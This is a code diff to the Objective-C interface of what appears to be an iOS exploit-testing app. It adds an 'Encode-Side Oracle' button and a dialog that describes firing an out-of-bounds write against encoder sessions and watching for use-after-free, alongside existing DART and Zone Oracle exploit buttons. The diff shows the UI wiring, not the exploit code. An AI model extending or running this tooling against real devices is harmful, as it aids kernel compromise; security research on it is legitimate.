@@ -95,9 +95,10 @@
         {@"🔄 DART Re-claim (8MB)", @selector(runDARTReclaim), UIColor.systemPurpleColor},
         {@"💥 Full DART Primitive", @selector(confirmDARTPrimitive), [UIColor colorWithRed:0.7 green:0.1 blue:0.1 alpha:1.0]},
         {@"🔬 Zone Oracle", @selector(confirmZoneOracle), [UIColor colorWithRed:0.1 green:0.6 blue:0.5 alpha:1.0]},
+        {@"🧬 Encode-Side Oracle", @selector(confirmEncodeSideOracle), [UIColor colorWithRed:0.1 green:0.4 blue:0.7 alpha:1.0]},
     };
 
-    for (int i = 0; i < 7; i++) {
+    for (int i = 0; i < 8; i++) {
         UIButton *btn = [UIButton buttonWithType:UIButtonTypeSystem];
         [btn setTitle:exploitBtns[i].title forState:UIControlStateNormal];
         [btn addTarget:self action:exploitBtns[i].action forControlEvents:UIControlEventTouchUpInside];
@@ -360,6 +361,33 @@
         style:UIAlertActionStyleDefault handler:^(UIAlertAction *a) {
         [self runExploitAsync:@"Zone Oracle" block:^NSArray<ExploitResult *> *(ExploitProgressBlock p) {
             return [AVE2Exploit executeZoneOracle:p];
+        }];
+    }]];
+
+    [self presentViewController:alert animated:YES completion:nil];
+}
+
+- (void)confirmEncodeSideOracle {
+    if (self.running) return;
+    UIAlertController *alert = [UIAlertController
+        alertControllerWithTitle:@"🧬 Encode-Side Oracle"
+        message:@"Encodes frames on corrupted victim sessions to detect which "
+                @"internal field the OOB write hits:\n\n"
+                @"Phase 1: Baseline — encode on clean victims, capture output\n"
+                @"Phase 2: Fire OOB — corrupt victim internals\n"
+                @"Phase 3: Re-encode — compare output against baseline\n"
+                @"Phase 4: Teardown — destroy corrupted victims, watch for UAF\n\n"
+                @"Low panic risk (possible if buffer pointer corruption "
+                @"causes stale DMA access during encode).\n\n"
+                @"Run?"
+        preferredStyle:UIAlertControllerStyleAlert];
+
+    [alert addAction:[UIAlertAction actionWithTitle:@"Cancel"
+        style:UIAlertActionStyleCancel handler:nil]];
+    [alert addAction:[UIAlertAction actionWithTitle:@"Probe It"
+        style:UIAlertActionStyleDefault handler:^(UIAlertAction *a) {
+        [self runExploitAsync:@"Encode-Side Oracle" block:^NSArray<ExploitResult *> *(ExploitProgressBlock p) {
+            return [AVE2Exploit executeEncodeSideOracle:p];
         }];
     }]];
 
